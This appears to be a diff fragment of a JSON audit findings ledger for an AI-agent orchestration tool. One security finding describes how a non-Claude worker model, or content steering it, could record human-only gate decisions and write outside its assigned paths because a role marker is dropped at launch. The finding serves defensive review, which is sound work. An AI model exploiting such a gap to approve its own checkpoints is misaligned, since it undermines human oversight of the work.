+          "sketch": "it('a subagent worker may finish its own bolt or the profile does not allow it', async () => {\n  const fixture = makeRunFixture();\n  await startBolt(fixture, B.short, 'subagent');\n  const run = await runRun(fixture, ['finish', B.short, '--outcome', 'completed'], { env: { AIDLC_ROLE: 'worker', AIDLC_BACKEND: 'subagent' } });\n  expect(run.code, run.stderr).toBe(0);\n});"
+        },
+        "rule": "worker-permission-profile#AC-2",
+        "severity": "low",
+        "spec_ref": "worker-permission-profile#AC-2",
+        "title": "aidlc-run finish refuses a subagent worker for its own bolt although its profile allows it",
+        "trigger": "Subagent bolt worker of bolt B runs `export AIDLC_ROLE=worker AIDLC_BACKEND=subagent; cd <wt> && aidlc-run finish B --outcome completed`: profile.ts:206 allows it, cli.ts:251-252 reads `own = undefined`, `isWorkerRole` is true, `undefined !== \"B\"`, RunRefusedError exit 3 \"a worker may end only the run of its own bolt (AIDLC_BOLT=)\"."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": null,
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "OPEN",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.7,
+      "fingerprint": "fc9098b1bc1ab0a9b81884c37bf73de39526f903dbda7cdd551a07b22971982e",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "a0c1b91e31c6",
+      "history": [
+        {
+          "at": "2026-10-21T04:12:43Z",
+          "event": "ingested",
+          "round": 2
+        }
+      ],
+      "id": "f-fc9098b1bc1a",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "the bolt worker model of a non-Claude client, or content that steers it",
+          "gain": "record human-only gate decisions (finding acceptance, checkpoints) for its own bolt and write outside the bolt paths"
+        },
+        "category": "control-regression",
+        "claim": "For every client other than claude-code that names an orca_agent (codex in the shipped catalogue), aidlc-run start now launches the worker with neither the permission profile nor the AIDLC_ROLE marker, and aidlc-gate's refusal of human-only decisions depends solely on that variable, so such a worker can record human decisions for its bolt.",
+        "confidence": 0.7,
+        "evidence": [
+          {
+            "note": "codex client names orca_agent codex",
+            "ref": ".specsmd/aidlc/model-catalog.yaml:22",
+            "role": "source"
+          },
+          {
+            "note": "non-claude clients are forced to orca",
+            "ref": "integrations/specsmd/src/run/select.ts:165-166",
+            "role": "source"
+          },
+          {
+            "note": "single-step launch chosen for every non-claude client with an agent",
+            "ref": "integrations/specsmd/src/run/start.ts:269",
+            "role": "sink"
+          },
+          {
+            "note": "argv carries no worker environment and no settings",
+            "ref": "integrations/specsmd/src/run/launch.ts:156-169",
+            "role": "sink"
+          },
+          {
+            "note": "human-decision refusal keyed on the environment only",
+            "ref": "integrations/specsmd/src/gate/loop/gate-cli.ts:95-103",
+            "role": "missing-guard"
+          },
+          {
+            "note": "isWorkerRole false when AIDLC_ROLE is absent",
+            "ref": "integrations/specsmd/src/gate/loop/worker-role.ts:36-40",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "A worker of a non-Claude client can accept findings, approve checkpoints and dispose conflicts that the loop reserves for the human, and writes outside its paths are unrestricted; the only signal is the note profile_enforced: false and the brief text (brief.ts:64). The story leaves profiles for non-Claude clients out of scope, but the marker and the PC-1 refusal are not profile features. Severity would rise to high if Orca's worker-start cannot pass environment variables at all, leaving no way to restore the refusal; it would fall to low if starting such a worker requires an explicit human acknowledgement.",
+        "location": {
+          "file": "integrations/specsmd/src/run/start.ts",
+          "line_end": 269,
+          "line_start": 269,
+          "snippet": "if (plan.selection.backend === \"orca\" && plan.agent !== null) {",
+          "symbol": "launchOf"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Pass the worker marker to the single-step launch (an env wrapper or an Orca environment option) or refuse the start for clients that cannot carry it unless a human flag acknowledges the unenforced run; record the decision in the delegation decision record.",
+        "repro": {
+          "kind": "test",
+          "language": "ts",
+          "sketch": "// start.test.ts: assignment client codex, backend orca\nconst result = await start(fixture, B.long, ['--backend', 'orca'], fake);\nconst argv = field(resultOf(result), 'launch')['argv'] as string[];\nexpect(argv.join(' ')).toContain('AIDLC_ROLE=worker'); // today: absent"
+        },
+        "rule": "CWE-693",
+        "severity": "medium",
+        "spec_ref": "runner-plan#PC-1",
+        "title": "Single-step Orca launch drops the worker marker, so the gate's human-decision refusal no longer applies",
+        "trigger": "construction.worker resolves to a codex model; select.ts:165-166 forces orca (rule non-claude-client); start.ts:416-419 takes orca_agent codex; start.ts:269-280 builds `orca orchestration worker-start --agent codex ...` (launch.ts:156-169) with no environment assignments. The Codex worker in the bolt worktree runs `aidlc-gate finding accept <id> ...` or approves a checkpoint: refuseWorker (gate-cli.ts:95-103) calls isWorkerRole, which is false without AIDLC_ROLE (worker-role.ts:36-40), and no Claude hook runs for that client. Expected: the marker (at least AIDLC_ROLE, AIDLC_BOLT, AIDLC_COORDINATOR_ROOT) is set for every bolt worker, or the start is refused unless the human opts in to an unenforced run."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [],
+      "resolution": null,
+      "severity": "medium",
+      "severity_reported": "medium",
+      "status": "OPEN",
+      "verification": {
+        "status": "unverified",
+        "votes": []
       }
     },
     {
@@ -2322,6 +3505,14 @@
         "security": "ok"
       },
       "round": 1
+    },
+    {
+      "roles": {
+        "edge-case": "ok",
+        "functional": "ok",
+        "security": "ok"
+      },
+      "round": 2
     }
   ],
   "schema": "aidlc-findings-ledger/v1",
